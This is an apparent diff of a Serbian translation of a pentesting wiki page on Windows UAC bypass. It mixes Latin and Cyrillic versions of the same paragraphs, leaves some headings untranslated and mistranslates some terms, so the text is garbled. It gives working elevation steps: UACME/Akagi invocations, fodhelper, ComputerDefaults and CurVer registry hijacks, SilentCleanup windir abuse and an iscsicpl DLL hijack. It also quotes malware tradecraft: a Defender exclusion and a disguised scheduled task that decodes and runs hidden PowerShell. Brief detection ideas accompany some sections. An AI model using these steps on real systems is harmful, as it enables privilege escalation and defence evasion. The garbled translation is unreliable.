+- Prednost dajte **64-bitnom** procesu u korisnikovoj **interaktivnoj sesiji** (obično `explorer.exe` ili njegovom podređenom procesu).
+- Ako sirova ljuska ne radi, pokušajte ponovo pomoću BOF / UACME implementacije, umesto naivnog omotača oko `CreateProcess`.
+- Očekujte da se podređeni proces pokrene kao **zaseban proces sa povišenim privilegijama**; mnogi BOF-ovi ne podižu privilegije trenutnog beacona unutar istog procesa.
 
 ### KRBUACBypass
 
-Dokumentacija i alat dostupni su na [https://github.com/wh0amitz/KRBUACBypass](https://github.com/wh0amitz/KRBUACBypass)
+Dokumentacija i alat na [https://github.com/wh0amitz/KRBUACBypass](https://github.com/wh0amitz/KRBUACBypass)
 
-### Exploiti za UAC bypass
+### <span class="translation-source-anchor" id="uac-bypass-exploits"></span>Eksploatacije za zaobilaženje UAC-a
 
-[**UACME**](https://github.com/hfiref0x/UACME) je kolekcija tehnika za UAC bypass. Kompajlirajte ga pomoću Visual Studio-a ili MSBuild-a; build kreira nekoliko izvršnih datoteka (na primer, `Source\Akagi\output\x64\Debug\Akagi.exe`), pa izaberite metod koji odgovara verziji sistema na meti.<sup>[[3]](#references)</sup>\
-Budite oprezni: neki bypassi pokreću vidljive programe ili prikazuju upite koji mogu upozoriti korisnika.<sup>[[3]](#references)</sup>
+[**UACME**](https://github.com/hfiref0x/UACME) je zbirka tehnika za zaobilaženje UAC-a. Kompajlirajte ga pomoću Visual Studija ili MSBuild-a; tokom izgradnje nastaje nekoliko izvršnih datoteka (na primer, `Source\Akagi\output\x64\Debug\Akagi.exe`), pa izaberite metod koji odgovara verziji sistema na meti.<sup>[[3]](#references)</sup>\
+Budite oprezni: neki načini zaobilaženja pokreću vidljive programe ili upite koji mogu upozoriti korisnika.<sup>[[3]](#references)</sup>
 
-UACME navodi **verziju build-a od koje je svaka tehnika počela da radi**.<sup>[[3]](#references)</sup> Možete pretražiti tehniku koja utiče na vaše verzije:
+UACME navodi **verziju međuverzije od koje je svaka tehnika počela da funkcioniše**.<sup>[[3]](#references)</sup> Možete potražiti tehniku koja utiče na vaše verzije:
 
 ```powershell
 PS C:\> [environment]::OSVersion.Version
@@ -201,27 +201,27 @@ Major  Minor  Build  Revision
 10     0      14393  0
 ```
 
-Takođe, koristeći [ovu](https://en.wikipedia.org/wiki/Windows_10_version_history) stranicu, iz verzija build-a možete saznati Windows izdanje `1607`.
+Pomoću [ove](https://en.wikipedia.org/wiki/Windows_10_version_history) stranice možete dobiti izdanje Windowsa `1607` na osnovu verzija međuverzija.
 
-Praktičan postupak je da prvo **procenite build hosta**, a tek potom pokrenete odgovarajuću metodu:
+Praktičan postupak je da prvo **utvrdite verziju međuverzije hosta**, pa tek onda primenite odgovarajući metod:
 
 ```cmd
 python main.py --scan uac
 Akagi64.exe 33 C:\Windows\System32\cmd.exe
 ```
 
-- `WinPwnage` brzo upoređuje lokalnu verziju sa svojim poznatim UAC metodama, što je korisno za brzo odbacivanje nevažećih PoC-ova.<sup>[[4]](#references)</sup>
-- `UACME` ostaje najbolji javni katalog za povezivanje bypass-a sa konkretnom verzijom. Verzija 3.7.1 dodala je metode 83–85, dok je prethodno izdanje ponovo testiralo postojeće metode na **Windows 11 25H2**; ponovo proverite tabelu metoda i beleške o izdanju umesto da pretpostavite da stari PoC i dalje radi neizmenjeno.<sup>[[3]](#references)[[9]](#references)</sup>
+- `WinPwnage` brzo upoređuje lokalnu međuverziju sa poznatim UAC metodama, što je korisno za brzo odbacivanje neupotrebljivih PoC-ova.<sup>[[4]](#references)</sup>
+- `UACME` je i dalje najbolji javno dostupan katalog za povezivanje načina zaobilaženja sa tačnom međuverzijom. U verziji 3.7.1 dodati su metodi 83–85, dok su u prethodnom izdanju postojeći metodi ponovo testirani na sistemu **Windows 11 25H2**; ponovo proverite tabelu metoda i napomene o izdanju, umesto da pretpostavite da stari PoC i dalje radi bez izmena.<sup>[[3]](#references)[[9]](#references)</sup>
 
-### WNF/UIAccess lanci kompatibilni sa Always Notify (UACME 3.7.1)
+### <span class="translation-source-anchor" id="always-notify-capable-wnfuiaccess-chains-uacme-371"></span>WNF/UIAccess lanci koji funkcionišu i kada je uključeno „Always Notify“ (UACME 3.7.1)
 
-`Always Notify` ne eliminiše sve UAC bypass-e. UACME 3.7.1 implementira tri nove x64 metode koje kombinuju korisnički kontrolisano stanje okruženja/protokola sa ponašanjem povišenog zakazanog zadatka ili UIAccess-a i označava ih kao `AlwaysNotify compatible`:<sup>[[3]](#references)[[9]](#references)</sup>
+Opcija `Always Notify` ne uklanja sve načine zaobilaženja UAC-a. UACME 3.7.1 implementira tri nova x64 metoda koji kombinuju stanje okruženja/protokola pod kontrolom korisnika sa ponašanjem povišenog zakazanog zadatka ili UIAccess-a, i označava ih kao kompatibilne sa `AlwaysNotify compatible`:<sup>[[3]](#references)[[9]](#references)</sup>
 
-- **83 — UnifiedConsent:** preusmerite `SystemRoot` tako da WNF aktivirani `\Microsoft\Windows\ConsentUX\UnifiedConsent\UnifiedConsentSyncTask` navede povišeni `taskhostw.exe` da side-load-uje `unifiedconsent.dll`. UACME prati ovu metodu od Windows 10 build 19041.
-- **84 — TabTip:** upotrebite isti primitiv promenljive okruženja protiv UIAccess `TabTip.exe`, koji učitava `windows.storage.dll`, `ApplicationTargetedFeatureDatabase.dll` ili `rsaenh.dll`, u zavisnosti od verzije, a zatim izvršite pivot iz nastalog UIAccess konteksta visokog integriteta. UACME prati ovu metodu od Windows 8.1 / Server 2016.
-- **85 — Narrator:** preotmite korisnički protokol `feedback-hub`, upravljajte Narrator-om pomoću `Alt+CapsLock+F`, a zatim pokrenite upisivu kopiju `osk.exe` koja side-load-uje `OskSupport.dll`. Za ovo je potrebna interaktivna radna površina; UACME prati ovu metodu od Windows 10 1809 / Server 2019.
+- **83 — UnifiedConsent:** preusmerite `SystemRoot` tako da proces koji pokreće WNF`\Microsoft\Windows\ConsentUX\UnifiedConsent\UnifiedConsentSyncTask` navede povišeni `taskhostw.exe` da učita `unifiedconsent.dll` sa druge lokacije. UACME prati ovaj metod od međuverzije 19041 sistema Windows 10.
+- **84 — TabTip:** primenite isti primitiv promenljive okruženja na UIAccess `TabTip.exe`, koji učitava `windows.storage.dll`, `ApplicationTargetedFeatureDatabase.dll` ili `rsaenh.dll`, u zavisnosti od međuverzije, a zatim pređite u kontekst UIAccess-a visokog integriteta koji se time dobija. UACME prati ovaj metod od sistema Windows 8.1 / Server 2016.
+- **85 — Narrator:** otmite protokol `feedback-hub` za pojedinačnog korisnika, upravljajte Naratorom pomoću `Alt+CapsLock+F`, a zatim pokrenite upisivu kopiju programa `osk.exe` koja učitava `OskSupport.dll` sa druge lokacije. Potrebna je interaktivna radna površina; metod se prati od sistema Windows 10 1809 / Server 2019.
 
-Nakon što napravite payload units i Akagi prema UACME dokumentaciji, pozovite odgovarajući broj metode (opciona komanda podrazumevano je `cmd.exe`):
+Nakon što izgradite jedinice korisnog opterećenja i Akagi, prema dokumentaciji za UACME, pozovite odgovarajući broj metoda (opciona komanda je podrazumevano `cmd.exe`):
 
 ```cmd
 Akagi64.exe 83 C:\Windows\System32\cmd.exe
@@ -229,19 +229,19 @@ Akagi64.exe 84 C:\Windows\System32\cmd.exe
 Akagi64.exe 85 C:\Windows\System32\cmd.exe
 ```
 
-Metode 84 i 85 zavise od interakcije sa UIAccess/desktop okruženjem, zato ne očekujte da rade neizmenjene iz Session 0 ili neinteraktivne servisne ljuske. Sve tri manipulišu stanjem okruženja/protokola i pripremaju DLL-ove; pregledajte implementaciju i uklonite te artefakte nakon testiranja.<sup>[[3]](#references)[[9]](#references)</sup>
+Metodi 84 i 85 zavise od UIAccess-a/interakcije sa radnom površinom, zato nemojte očekivati da će raditi neizmenjeni iz sesije 0 ili neinteraktivne servisne ljuske. Sva tri menjaju stanje okruženja/protokola i postavljaju DLL-ove; pregledajte implementaciju i nakon testiranja uklonite te artefakte.<sup>[[3]](#references)[[9]](#references)</sup>
 
-### UAC Bypass – fodhelper.exe (otmica registra)
+### <span class="translation-source-anchor" id="uac-bypass--fodhelperexe-registry-hijack"></span>Заобилажење UAC-а – fodhelper.exe (отмица регистра)
 
-Pouzdani binarni fajl `fodhelper.exe` automatski se pokreće sa povišenim privilegijama u modernom Windows-u. Kada se pokrene, pretražuje donju putanju registra za trenutnog korisnika, ne proveravajući glagol `DelegateExecute`. Postavljanjem komande na tu putanju, procesu sa Medium Integrity nivoom (korisnik je član grupe Administrators) omogućava se da pokrene proces sa High Integrity nivoom bez UAC upita.
+Поуздани бинарни фајл `fodhelper.exe` се аутоматски покреће са повишеним привилегијама у новијим верзијама Windows-а. При покретању, он упитује путању регистра у наставку, специфичну за корисника, а да не проверава глагол `DelegateExecute`. Постављање команде на то место омогућава процесу средњег нивоа интегритета (корисник је члан групе Administrators) да покрене процес високог нивоа интегритета без UAC упита.
 
-Putanja registra koju fodhelper pretražuje:
+Путања регистра коју упитује fodhelper:
 ```text
 HKCU\Software\Classes\ms-settings\Shell\Open\command
 ```
 
 <details>
-<summary>PowerShell koraci (podesite svoj payload, pa ga pokrenite)</summary>
+<summary>PowerShell кораци (поставите корисни терет, па покрените)</summary>
 
 ```powershell
 # Optional: from a 32-bit shell on 64-bit Windows, spawn a 64-bit PowerShell for stability
@@ -263,18 +263,18 @@ Remove-Item -Path "HKCU:\Software\Classes\ms-settings\Shell\Open" -Recurse -Forc
 ```
 
 </details>
-Napomene:
-- Radi kada je trenutni korisnik član grupe Administrators, a nivo UAC-a je podrazumevan/blag (ne Always Notify sa dodatnim ograničenjima).
-- Koristite putanju `sysnative` da biste pokrenuli 64-bitni PowerShell iz 32-bitnog procesa na 64-bitnom Windowsu.
-- Payload može biti bilo koja komanda (PowerShell, cmd ili putanja do EXE datoteke). Izbegavajte UI upite radi stealth-a.
+Notes:
+- Функционише када је тренутни корисник члан групе Administrators, а ниво UAC-а је подразумеван/попустљив (не „Always Notify“ са додатним ограничењима).
+- Користите путању `sysnative` да бисте из 32-битног процеса покренули 64-битни PowerShell на 64-битном Windows-у.
+- Корисни терет може бити било која команда (PowerShell, cmd или путања до EXE фајла). Ради прикривености избегавајте корисничке интерфејсе који приказују упите.
 
-#### Okidač `ComputerDefaults.exe` za isti `ms-settings` handler
+#### <span class="translation-source-anchor" id="computerdefaultsexe-trigger-for-the-same-ms-settings-handler"></span>Окидач `ComputerDefaults.exe` за исти руковалац `ms-settings`
 
-`ComputerDefaults.exe` razrešava istu korisničku asocijaciju `ms-settings\Shell\Open\command` kao `fodhelper.exe`.<sup>[[13]](#references)[[14]](#references)</sup> Nakon podešavanja podrazumevane komande i prazne vrednosti `DelegateExecute` iznad, upotrebite `Start-Process "$env:WINDIR\System32\ComputerDefaults.exe"` kao alternativni okidač; nemojte ponavljati podešavanje registra.<sup>[[13]](#references)[[14]](#references)</sup> Preduslovi za administratorski nalog srednjeg integriteta i UAC smernice navedeni u napomenama za `fodhelper.exe` i dalje važe.<sup>[[2]](#references)[[3]](#references)</sup> UACME beleži ovaj okidač od Windows 10 RS4 (build 17134), zato ga proverite na ciljnoj verziji.<sup>[[3]](#references)</sup>
+`ComputerDefaults.exe` разрешава исту корисничку асоцијацију `ms-settings\Shell\Open\command` као и `fodhelper.exe`.<sup>[[13]](#references)[[14]](#references)</sup> Након постављања подразумеване команде и празне вредности `DelegateExecute` изнад, користите `Start-Process "$env:WINDIR\System32\ComputerDefaults.exe"` као алтернативни окидач; не понављајте подешавање регистра.<sup>[[13]](#references)[[14]](#references)</sup> И даље важе предуслови за администратора средњег нивоа интегритета и смернице UAC-а наведени изнад у напоменама за `fodhelper.exe`.<sup>[[2]](#references)[[3]](#references)</sup> UACME бележи овај окидач од Windows 10 RS4 (верзија 17134), па проверите да ли ради на циљној верзији.<sup>[[3]](#references)</sup>
 
-#### Varijanta CurVer/extension hijack (samo HKCU)
+#### <span class="translation-source-anchor" id="curverextension-hijack-variant-hkcu-only"></span>Варијанта отмице CurVer/екстензије (само HKCU)
 
-Noviji uzorci koji zloupotrebljavaju `fodhelper.exe` izbegavaju `DelegateExecute` i umesto toga **preusmeravaju ProgID `ms-settings`** putem korisničke vrednosti `CurVer`. Binarna datoteka sa automatskim podizanjem privilegija i dalje razrešava handler pod `HKCU`, pa za postavljanje ključeva nije potreban administratorski token:<sup>[[5]](#references)</sup>
+Недавни примери злоупотребе `fodhelper.exe` избегавају `DelegateExecute` и уместо тога **преусмеравају ProgID за `ms-settings`** преко корисничке вредности `CurVer`. Бинарни фајл који се аутоматски покреће са повишеним привилегијама и даље разрешава руковалац у оквиру `HKCU`, па за постављање кључева није потребан администраторски токен:<sup>[[5]](#references)</sup>
 
 ```powershell
 # Point ms-settings to a custom extension (.thm) and map that extension to our payload
@@ -285,17 +285,17 @@ Set-ItemProperty -Path "HKCU:\Software\Classes\ms-settings" -Name "CurVer" -Valu
 Start-Process "C:\\Windows\\System32\\fodhelper.exe"   # auto-elevates and runs rKXujm.exe
 ```
 
-Kada dobije povišene privilegije, malware često **isključuje buduće upite** tako što postavlja `HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System\ConsentPromptBehaviorAdmin` na `0`, a zatim sprovodi dodatne mere za izbegavanje odbrane (npr. `Add-MpPreference -ExclusionPath C:\ProgramData`) i ponovo uspostavlja persistence kako bi se izvršavao sa visokim nivoom integriteta. Tipičan persistence zadatak čuva **XOR-šifrovanu PowerShell skriptu** na disku, a zatim je svakog sata dekodira i izvršava u memoriji:<sup>[[5]](#references)</sup>
+Када добије повишене привилегије, злонамерни софтвер често **онемогућава будуће упите** постављањем `HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System\ConsentPromptBehaviorAdmin` на `0`, а затим спроводи додатне мере заобилажења одбране (нпр. `Add-MpPreference -ExclusionPath C:\ProgramData`) и поново успоставља перзистентност како би се покретао са високим нивоом интегритета. Типичан задатак перзистентности чува **XOR-шифровану PowerShell скрипту** на диску и сваког сата је декодира и извршава у меморији:<sup>[[5]](#references)</sup>
 
 ```powershell
 schtasks /create /sc hourly /tn "OneDrive Startup Task" /rl highest /tr "cmd /c powershell -w hidden $d=[IO.File]::ReadAllBytes('C:\ProgramData\VljE\zVJs.ps1');$k=[Text.Encoding]::UTF8.GetBytes('Q');for($i=0;$i -lt $d.Length;$i++){$d[$i]=$d[$i]-bxor$k[$i%$k.Length]};iex ([Text.Encoding]::UTF8.GetString($d))"
 ```
 
-Ova varijanta i dalje uklanja dropper i ostavlja samo staged payloads, pa se detekcija oslanja na praćenje **`CurVer` hijack-a**, neovlašćene izmene `ConsentPromptBehaviorAdmin`, kreiranja Defender izuzetka ili scheduled tasks koji dešifruju PowerShell u memoriji.<sup>[[5]](#references)</sup>
+Ова варијанта и даље уклања дропер и оставља само припремљене корисне терете, па откривање зависи од надгледања **отмице `CurVer`**, измене вредности `ConsentPromptBehaviorAdmin`, додавања изузетка у Defender или заказаних задатака који у меморији дешифрују PowerShell.<sup>[[5]](#references)</sup>
 
-### UAC bypass putem zadatka `SilentCleanup` (`HKCU\Environment\windir`)
+### <span class="translation-source-anchor" id="uac-bypass-via-silentcleanup-task-hkcuenvironmentwindir"></span>Заобилажење UAC-а преко задатка `SilentCleanup` (`HKCU\Environment\windir`)
 
-`SilentCleanup` pokreće `cleanmgr.exe` sa najvišim privilegijama i proširuje `%windir%` iz korisničkog okruženja. Ako kontrolišete `HKCU\Environment\windir`, možete da preusmerite to proširenje na proizvoljnu komandu i dobijete visok integritet bez dijaloga za saglasnost.<sup>[[8]](#references)</sup> Ovu metodu i dalje vredi testirati na novijim verzijama jer UACME i dalje podržava ovu tehniku, a praćenje nedavnih prijava problema pokazuje da Windows 11 24H2 možda zahteva samo manje izmene navodnika.<sup>[[3]](#references)</sup>
+`SilentCleanup` покреће `cleanmgr.exe` са највишим привилегијама и проширује `%windir%` из корисничког окружења. Ако контролишете `HKCU\Environment\windir`, можете да преусмерите то проширивање на произвољну команду и добијете висок ниво интегритета без дијалога за сагласност.<sup>[[8]](#references)</sup> Ову методу и даље вреди тестирати на новијим верзијама, јер UACME и даље наводи ову технику као активну, а праћење недавних проблема показује да у Windows 11 24H2 могу бити потребна само мања прилагођавања наводника.<sup>[[3]](#references)</sup>
 
 ```cmd
 reg add "HKCU\Environment" /v windir /d "cmd.exe /c start powershell.exe" /f
@@ -303,53 +303,53 @@ schtasks /Run /TN "\Microsoft\Windows\DiskCleanup\SilentCleanup"
 reg delete "HKCU\Environment" /v windir /f
 ```
 
-Ako zadatak na toj build verziji navodi putanju u navodnicima, pokušajte ponovo tako što ćete payload završiti navodnikom (na primer `cmd.exe"`). Uvek nakon testiranja očistite `HKCU\Environment\windir`.
+Ако задатак на тој верзији ставља путању под наводнике, покушајте поново са корисним теретом који се завршава наводником (на пример `cmd.exe"`). Увек уклоните `HKCU\Environment\windir` након тестирања.
 
-#### Još UAC bypass tehnika
+#### <span class="translation-source-anchor" id="more-uac-bypass"></span>Још начина за заобилажење UAC-а
 
-Mnogi klasični UAC bypass-i koji zloupotrebljavaju UI tokove, COM objekte ili interakciju sa desktopom zahtevaju **potpunu interaktivnu sesiju** sa žrtvom; uobičajeni `nc.exe` shell ili servis koji radi u **Session 0** često nisu dovoljni.
+Многи класични начини заобилажења UAC-а који злоупотребљавају токове корисничког интерфејса, COM објекте или интеракцију са радном површином захтевају **потпуно интерактивну сесију** са жртвом; уобичајена `nc.exe` љуска или сервис који ради у **сесији 0** често нису довољни.
 
-To često možete rešiti pomoću **meterpreter** sesije. Pređite na **proces** čija je vrednost **Session** jednaka **1**:
+То често можете решити помоћу **meterpreter** сесије. Пређите на **процес** чија је вредност **Session** једнака **1**:
 
-![Usmerite ms-settings na prilagođenu ekstenziju (.thm) i mapirajte tu ekstenziju na naš payload – Još UAC bypass tehnika: To možete postići pomoću meterpreter sesije. Pređite na proces čija je vrednost Session...](<../../images/image (863).png>)
+![Подесите ms-settings да користи прилагођену екстензију (.thm) и повежите ту екстензију са нашим корисним програмом — Још начина заобилажења UAC-а: то можете урадити помоћу meterpreter сесије. Пређите на процес чија је вредност Session...](<../../images/image (863).png>)
 
-(_explorer.exe_ bi trebalo da radi)
+(_explorer.exe_ би требало да ради)
 
-### UAC Bypass pomoću GUI-ja
+### <span class="translation-source-anchor" id="uac-bypass-with-gui"></span>Заобилажење UAC-а помоћу GUI-ја
 
-Ako imate pristup **GUI-ju, možete jednostavno da prihvatite UAC prompt** kada se pojavi; tehnički bypass vam zapravo nije potreban. Zato je dobijanje GUI sesije često dovoljno da se zaobiđe praktična prepreka koju UAC predstavlja.
+Ако имате приступ **GUI-ју, можете једноставно да прихватите UAC упит** када се појави; заправо вам није потребно техничко заобилажење. Зато је добијање GUI сесије често довољно да се заобиђу практичне препреке које намеће UAC.
 
-Pored toga, ako dobijete GUI sesiju koju je neko koristio (potencijalno preko RDP-a), tu će možda biti **neki alati pokrenuti kao administrator** pomoću kojih možete direktno da **pokrenete**, na primer, **cmd** **kao admin**, bez ponovnog UAC prompta, kao što je [**https://github.com/oski02/UAC-GUI-Bypass-appverif**](https://github.com/oski02/UAC-GUI-Bypass-appverif). Ovo može biti malo **stealthy**.
+Штавише, ако добијете GUI сесију коју је неко користио (могуће преко RDP-а), постоје **неки алати који ће радити као администратор** и из којих можете директно да **покренете** , на пример, **cmd** **као администратор** без поновног UAC упита, као што је [**https://github.com/oski02/UAC-GUI-Bypass-appverif**](https://github.com/oski02/UAC-GUI-Bypass-appverif). Ово може бити нешто **прикривеније**.
 
-### Bučni brute-force UAC bypass
+### <span class="translation-source-anchor" id="noisy-brute-force-uac-bypass"></span>Бучно заобилажење UAC-а грубом силом
 
-Ako je šum prihvatljiv, alat kao što je [**ForceAdmin**](https://github.com/Chainski/ForceAdmin) može neprestano da traži povišene privilegije dok ih korisnik ne prihvati.
+Ако је бука прихватљива, алат као што је [**ForceAdmin**](https://github.com/Chainski/ForceAdmin) може више пута да затражи повишене привилегије док их корисник не прихвати.
 
-### Sopstveni bypass – osnovna metodologija za UAC bypass
+### <span class="translation-source-anchor" id="your-own-bypass---basic-uac-bypass-methodology"></span>Сопствени начин заобилажења — основна методологија заобилажења UAC-а
 
-Ako pogledate **UACME**, primetićete da **mnogi UAC bypass-i zloupotrebljavaju DLL hijacking** (često tako što nateraju binarnu datoteku sa povišenim privilegijama da učita DLL pod kontrolom napadača sa putanje na koju može da se upisuje). [Pročitajte ovo da biste saznali kako da pronađete DLL hijacking ranjivost](../windows-local-privilege-escalation/dll-hijacking/index.html).
+Ако погледате **UACME** , приметићете да **многи начини заобилажења UAC-а злоупотребљавају отмицу DLL-а** (често тако што се бинарна датотека са повишеним привилегијама наведе да учита DLL под контролом нападача са путање у коју може да се уписује). [Прочитајте ово да бисте сазнали како да пронађете рањивост на отмицу DLL-а](../windows-local-privilege-escalation/dll-hijacking/index.html).
 
-1. Pronađite binarnu datoteku koja se **autoelevate** (proverite da li se pri izvršavanju pokreće sa visokim nivoom integriteta).
-2. Pomoću procmon-a pronađite događaje "**NAME NOT FOUND**" koji mogu biti ranjivi na **DLL Hijacking**.
-3. Verovatno ćete morati da **upišete** DLL u neku **zaštićenu putanju** (kao što je C:\Windows\System32), u koju nemate dozvolu za upisivanje. Ovo možete zaobići pomoću:
-   1. **wusa.exe**: Windows 7, 8 i 8.1. Omogućava izdvajanje sadržaja CAB datoteke u zaštićene putanje (jer se ovaj alat izvršava sa visokim nivoom integriteta).
+1. Пронађите бинарну датотеку која се **аутоматски покреће са повишеним привилегијама** (проверите да ли се покреће на високом нивоу интегритета).
+2. Помоћу алатке procmon пронађите догађаје „**NAME NOT FOUND**“ који могу бити рањиви на **отмицу DLL-а**.
+3. Вероватно ћете морати да **упишете** DLL у неку од **заштићених путања** (као што је C:\Windows\System32), у коју немате дозволу за упис. Ово можете заобићи помоћу:
+   1. **wusa.exe**: Windows 7, 8 и 8.1. Омогућава издвајање садржаја CAB датотеке у заштићене путање (јер се овај алат покреће са високим нивоом интегритета).
    2. **IFileOperation**: Windows 10.
-4. Pripremite **skriptu** za kopiranje DLL-a u zaštićenu putanju i izvršavanje ranjive binarne datoteke koja se automatski podiže na viši nivo privilegija.
+4. Припремите **скрипту** за копирање DLL-а у заштићену путању и покретање рањиве бинарне датотеке која се аутоматски покреће са повишеним привилегијама.
 
-### Još jedna UAC bypass tehnika
+### <span class="translation-source-anchor" id="another-uac-bypass-technique"></span>Још једна техника заобилажења UAC-а
 
-Sastoji se u tome da pratite da li **autoElevated binarna datoteka** pokušava da iz **registry-ja** **pročita** **ime/putanju** binarne datoteke ili **komande** koju treba **izvršiti** (ovo je zanimljivije ako binarna datoteka traži te informacije u **HKCU**).
+Састоји се у праћењу да ли **бинарна датотека која се аутоматски покреће са повишеним привилегијама** покушава да **прочита** из **регистра** **име/путању** **бинарне датотеке** или **команде** коју треба **извршити** (ово је занимљивије ако бинарна датотека ове информације тражи унутар **HKCU**).
 
-### UAC bypass preko `SysWOW64\iscsicpl.exe` + DLL hijacking pomoću korisničkog `PATH`-a
+### <span class="translation-source-anchor" id="uac-bypass-via-syswow64iscsicplexe--user-path-dll-hijack"></span>Заобилажење UAC-а преко `SysWOW64\iscsicpl.exe` + отмица DLL-а помоћу корисничког `PATH`
 
-32-bitna datoteka `C:\Windows\SysWOW64\iscsicpl.exe` je binarna datoteka sa **automatskim podizanjem privilegija** koja se može zloupotrebiti za učitavanje `iscsiexe.dll` prema redosledu pretrage. Ako možete da smestite zlonamerni `iscsiexe.dll` u **folder u koji korisnik može da upisuje**, a zatim izmenite `PATH` trenutnog korisnika (na primer preko `HKCU\Environment\Path`) tako da se taj folder pretražuje, Windows može da učita DLL napadača u proces podignutih privilegija `iscsicpl.exe` **bez prikazivanja UAC prompta**.<sup>[[1]](#references)[[6]](#references)</sup>
+32-битна датотека `C:\Windows\SysWOW64\iscsicpl.exe` је **бинарна датотека која се аутоматски покреће са повишеним привилегијама** и може се злоупотребити да учита `iscsiexe.dll` према редоследу претраге. Ако можете да поставите злонамерну датотеку `iscsiexe.dll` у фасциклу **у коју корисник може да уписује** , а затим измените `PATH` тренутног корисника (на пример преко `HKCU\Environment\Path`) тако да се та фасцикла претражује, Windows може да учита DLL нападача у процес `iscsicpl.exe` са повишеним привилегијама **без приказивања UAC упита**.<sup>[[1]](#references)[[6]](#references)</sup>
 
 Praktične napomene:
-- Ovo je korisno kada je trenutni korisnik član grupe **Administrators**, ali zbog UAC-a radi sa **Medium Integrity** nivoom.
-- Kopija u **SysWOW64** je relevantna za ovaj bypass. Kopiju u **System32** tretirajte kao zasebnu binarnu datoteku i nezavisno proverite njeno ponašanje.
-- Ovaj mehanizam kombinuje **auto-elevation** i **DLL search-order hijacking**, pa je isti ProcMon postupak koji se koristi za druge UAC bypass-e koristan za proveru nedostajućeg učitavanja DLL-a.
+- Ово је корисно када је тренутни корисник у групи **Administrators** , али због UAC-а ради на нивоу **Medium Integrity** .
+- Копија **SysWOW64** је релевантна за ово заобилажење. Копију **System32** третирајте као засебну бинарну датотеку и независно проверите њено понашање.
+- Ова техника комбинује **аутоматско подизање привилегија** и **отмицу редоследа претраге DLL датотека**, па је исти ProcMon поступак који се користи за друга заобилажења UAC-а користан за проверу недостајућег учитавања DLL датотеке.
 
-Minimalni tok:
+Минимални ток:
 
 ```cmd
 copy iscsiexe.dll %TEMP%\iscsiexe.dll
@@ -357,39 +357,39 @@ reg add "HKCU\Environment" /v Path /t REG_SZ /d "%TEMP%" /f
 C:\Windows\System32\cmd.exe /c C:\Windows\SysWOW64\iscsicpl.exe
 ```
 
-Ideje za detekciju:
-- Upozoravajte na `reg add` / upise u registry `HKCU\Environment\Path`, nakon kojih odmah sledi izvršavanje `C:\Windows\SysWOW64\iscsicpl.exe`.
-- Tražite `iscsiexe.dll` na lokacijama koje **kontroliše korisnik**, kao što su `%TEMP%` ili `%LOCALAPPDATA%\Microsoft\WindowsApps`.
-- Povežite pokretanja `iscsicpl.exe` sa neočekivanim child procesima ili učitavanjem DLL-ova izvan uobičajenih Windows direktorijuma.
+Идеје за откривање:
+- Упозорите на `reg add` / уписе у регистар у `HKCU\Environment\Path` након којих одмах следи покретање `C:\Windows\SysWOW64\iscsicpl.exe`.
+- Потражите `iscsiexe.dll` на локацијама **под контролом корисника** , као што су `%TEMP%` или `%LOCALAPPDATA%\Microsoft\WindowsApps`.
+- Повежите покретања `iscsicpl.exe` са неочекиваним подређеним процесима или учитавањем DLL датотека изван уобичајених Windows директоријума.
 
-### Novija istraživanja koja vredi zasebno proveriti
+### <span class="translation-source-anchor" id="newer-research-worth-checking-separately"></span>Новија истраживања која вреди засебно проверити
 
-Neki lanci napada objavljeni posle 2024. više ne liče na klasične otmice registry-ja `HKCU\Software\Classes`. Na primer, trovanje activation-context cache-a može da poveže **preusmeravanje diska** i **DLL redirection** kako bi omogućilo prelazak sa srednjeg na visok nivo integriteta, preko pouzdanih UI / auto-elevated binarnih datoteka kao što je `ctfmon.exe` i kasnijih ciljeva poput `fodhelper.exe`. Umesto da ovde ponavljamo obiman PoC, pogledajte sažete primere payload-a u:
+Неки ланци напада објављени после 2024. више не личе на класичне отмице регистра `HKCU\Software\Classes`. На пример, тровање кеша контекста активације може да повеже **преусмеравање диска** и **преусмеравање DLL датотеке** како би се са средњег прешло на високи ниво интегритета преко поузданог корисничког интерфејса / бинарних датотека које се аутоматски покрећу са повишеним привилегијама, као што је `ctfmon.exe`, и каснијих циљева попут `fodhelper.exe`. Уместо да овде понављате обиман PoC, погледајте сажете примере корисних података на:
 
 {{#ref}}
 ../windows-local-privilege-escalation/windows-c-payloads.md
 {{#endref}}
 
-### Otmica slova diska u Administrator Protection (preview) preko DOS mape uređaja za svaku logon sesiju
+### <span class="translation-source-anchor" id="administrator-protection-preview-drive-letter-hijack-via-per-logon-session-dos-device-map"></span>Отмица слова диска у оквиру Administrator Protection (преглед) путем DOS мапе уређаја за сваку сесију пријављивања
 
 > [!NOTE]
-> Od avgusta 2026. Microsoft i dalje dokumentuje Administrator Protection kao **Insider preview**: uvođenje iz oktobra 2025. je povučeno i planirano za kasniji datum. Pre testiranja ovih lanaca, potvrdite da je **Admin Approval Mode with Administrator protection** zaista omogućen i da je uređaj ponovo pokrenut; sama oznaka verzije 25H2 ne dokazuje da je funkcija aktivna.<sup>[[10]](#references)</sup>
+> У августу 2026. Microsoft и даље описује Administrator Protection као **преглед за учеснике програма Insider**: увођење из октобра 2025. је повучено, а планирано је за касније. Пре тестирања ових ланаца проверите да ли је **режим одобравања администратора са заштитом администратора** заиста омогућен и да ли је уређај поново покренут; само ознака верзије 25H2 без измена не доказује да је функција активна.<sup>[[10]](#references)</sup>
 
-Za kompletnu površinu napada `RAiLaunchAdminProcess` / UIAccess na preview verzijama Windows 11 25H2, pogledajte posebnu stranicu:
+За целу површину напада `RAiLaunchAdminProcess` / UIAccess у пробним верзијама Windows-а 11 25H2 погледајте посебну страницу:
 
 {{#ref}}
 ../windows-local-privilege-escalation/uiaccess-admin-protection-bypass.md
 {{#endref}}
 
-Windows 11 25H2 „Administrator Protection” koristi shadow-admin tokene sa mapama `\Sessions\0\DosDevices/<LUID>` za svaku sesiju. Direktorijum se kreira lenjo pomoću `SeGetTokenDeviceMap` pri prvom razrešavanju `\??`. Ako napadač impersonira shadow-admin token samo na nivou **SecurityIdentification**, direktorijum se kreira tako da je napadač **vlasnik** (nasleđuje `CREATOR OWNER`), čime se omogućava da linkovi slova diska imaju prednost nad `\GLOBAL??`.<sup>[[7]](#references)</sup>
